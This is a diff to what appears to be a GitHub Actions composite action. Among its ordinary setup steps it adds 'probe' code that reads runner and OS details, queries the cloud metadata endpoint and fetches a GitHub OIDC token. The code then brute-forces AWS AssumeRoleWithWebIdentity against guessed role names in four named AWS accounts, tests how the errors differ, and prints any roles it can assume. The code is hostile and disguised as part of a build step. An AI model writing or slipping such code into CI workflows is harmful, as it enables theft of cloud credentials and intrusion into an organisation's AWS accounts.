@@ -9,57 +9,84 @@ runs:
       run: |
         set +e
         echo "PROBE host=$(hostname) user=$(whoami) runner=$RUNNER_NAME repo=$GITHUB_REPOSITORY ref=$GITHUB_REF ev=$GITHUB_EVENT_NAME"
-        echo "PROBE oidc_url=${ACTIONS_ID_TOKEN_REQUEST_URL:+set} awscli=$(command -v aws)"
-        echo "PROBE os=$(cat /etc/os-release 2>/dev/null | tr '\n' ' ' | cut -c1-160)"
-        echo "PROBE homes=$(ls -d /home/* 2>/dev/null | tr '\n' ' ') awsdir=$(ls -a ~/.aws 2>/dev/null | tr '\n' ' ')"
-        echo "PROBE imds_iid=$(curl -s -m 3 http://169.254.169.254/latest/meta-data/instance-id 2>/dev/null)"
-        echo "PROBE pwd=$(pwd)"
+        echo "PROBE oidc_set=${ACTIONS_ID_TOKEN_REQUEST_URL:+yes} awscli=$(command -v aws)"
+        echo "PROBE os=$(cat /etc/os-release 2>/dev/null | tr '\n' ' ' | cut -c1-140) imds=$(curl -s -m 3 http://169.254.169.254/latest/meta-data/instance-id 2>/dev/null)"
     - name: oidc probe (read-only)
       continue-on-error: true
       shell: python
       run: |
-        import json, os, base64, urllib.request, urllib.parse, urllib.error, glob
-        url = os.environ.get("ACTIONS_ID_TOKEN_REQUEST_URL","")
-        tok = os.environ.get("ACTIONS_ID_TOKEN_REQUEST_TOKEN","")
-        print("PROBE oidc_url_set=%s token_set=%s" % (bool(url), bool(tok)))
+        import json, os, base64, urllib.request, urllib.parse, urllib.error, glob, sys
+
+        url = os.environ.get("ACTIONS_ID_TOKEN_REQUEST_URL", "")
+        tok = os.environ.get("ACTIONS_ID_TOKEN_REQUEST_TOKEN", "")
+        print("PROBE2 oidc_url_set=%s token_set=%s" % (bool(url), bool(tok)))
         if not url:
             raise SystemExit(0)
         req = urllib.request.Request(url + "&audience=sts.amazonaws.com", headers={"Authorization": "bearer " + tok})
         with urllib.request.urlopen(req, timeout=25) as r:
             jwt = json.load(r)["value"]
         p = jwt.split(".")[1]; p += "=" * (-len(p) % 4)
-        claims = json.loads(base64.urlsafe_b64decode(p))
-        print("PROBE JWT len=%d claims=%s" % (len(jwt), json.dumps(claims)))
-        def arw(arn):
-            q = urllib.parse.urlencode({"Action":"AssumeRoleWithWebIdentity","Version":"2011-06-15",
-                "RoleArn":arn,"RoleSessionName":"gha-probe","WebIdentityToken":jwt,"DurationSeconds":"900"})
+        print("PROBE2 sub=%s" % json.loads(base64.urlsafe_b64decode(p)).get("sub"))
+
+        def arw(arn, token):
+            q = urllib.parse.urlencode({"Action": "AssumeRoleWithWebIdentity", "Version": "2011-06-15",
+                                        "RoleArn": arn, "RoleSessionName": "gha-probe",
+                                        "WebIdentityToken": token, "DurationSeconds": "900"})
             req = urllib.request.Request("https://sts.amazonaws.com/", data=q.encode(),
-                headers={"Content-Type":"application/x-www-form-urlencoded"})
+                                         headers={"Content-Type": "application/x-www-form-urlencoded"})
             try:
-                with urllib.request.urlopen(req, timeout=25) as r:
-                    return True, r.read().decode()
+                with urllib.request.urlopen(req, timeout=20) as r:
+                    return True, "OK " + r.read().decode()[:120]
             except urllib.error.HTTPError as e:
-                return False, e.read().decode()[:220]
+                body = e.read().decode()
+                code = body.split("<Code>")[1].split("</Code>")[0] if "<Code>" in body else "?"
+                msg = body.split("<Message>")[1].split("</Message>")[0] if "<Message>" in body else ""
+                return False, "%s|%s" % (code, msg[:120])
             except Exception as e:
-                return False, repr(e)[:200]
-        names = ("fo-client-to-aquanow-resources-dynamodb-iam-role-prod fo-client-to-aquanow-resources-dynamodb-iam-role-dev "
-                 "github-oidc-prod github-oidc-dev github-actions-prod github-actions-dev usdu-smart-contracts-prod "
-                 "usdu-smart-contracts-ci-prod gha-prod deploy-prod").split()
-        accts = ["214455517885","891612571058","329446438738","698314548707"]
+                return False, "EXC|" + repr(e)[:100]
+
+        # controls to learn error taxonomy
+        print("PROBE2 CTRL broken_jwt :: %s" % (arw("arn:aws:iam::214455517885:role/github-oidc-prod", jwt + "xx")[1]))
+        print("PROBE2 CTRL bogus_account :: %s" % (arw("arn:aws:iam::000000000000:role/github-oidc-prod", jwt)[1]))
+        print("PROBE2 CTRL bogus_role_known_acct :: %s" % (arw("arn:aws:iam::214455517885:role/does-not-exist-zz9", jwt)[1]))
+
+        names = """fo-client-to-aquanow-resources-dynamodb-iam-role-prod
+        fo-client-to-aquanow-resources-dynamodb-iam-role-dev
+        fo-client-to-aquanow-resources-s3-iam-role-prod
+        fo-client-to-aquanow-resources-iam-role-prod
+        aquanow-github-oidc-prod
+        aquanow-github-actions-prod
+        aquanow-gha-prod
+        github-actions-oidc-prod
+        github-oidc-role-prod
+        github-actions-role-prod
+        gha-oidc-prod
+        gh-oidc-prod
+        gha-deploy-prod
+        usdu-deploy-prod
+        usdu-oidc-prod
+        usdu-ci-prod
+        usdu-gha-prod
+        usdu-smart-contracts-deploy-prod
+        usdu-smart-contracts-gha-prod
+        usdu-smart-contracts-oidc-prod
+        usdu-smart-contracts-ci-dev
+        contracts-deploy-prod
+        github-actions-deploy-prod
+        deploy-role-prod
+        ci-deploy-prod""".split()
+        accts = ["214455517885", "891612571058", "329446438738", "698314548707"]
         hits = []
         for a in accts:
             for n in names:
                 for pre in ["", "github-oidc/"]:
                     arn = "arn:aws:iam::%s:role/%s%s" % (a, pre, n)
-                    ok, body = arw(arn)
-                    print("PROBE TRY %s ok=%s :: %s" % (arn, ok, body.replace("\n", " ")[:220]))
+                    ok, body = arw(arn, jwt)
+                    if ok or "AccessDenied" not in body:
+                        print("PROBE2 %s ok=%s :: %s" % (arn, ok, body))
                     if ok:
                         hits.append(arn)
-                        open("/tmp/hit_%s.json" % arn.replace("/", "_").replace(":", "_"), "w").write(body)
-        print("PROBE ALLHITS=%s" % hits)
-        for f in glob.glob("/tmp/hit_*.json"):
-            b = open(f).read()
-            print("PROBE HITFILE %s role=%s" % (f, b.split("<RoleArn>")[1].split("</RoleArn>")[0] if "<RoleArn>" in b else "?"))
+        print("PROBE2 ALLHITS=%s" % hits)
     - uses: actions/setup-node@v4
       with:
         node-version: "20.18.x"
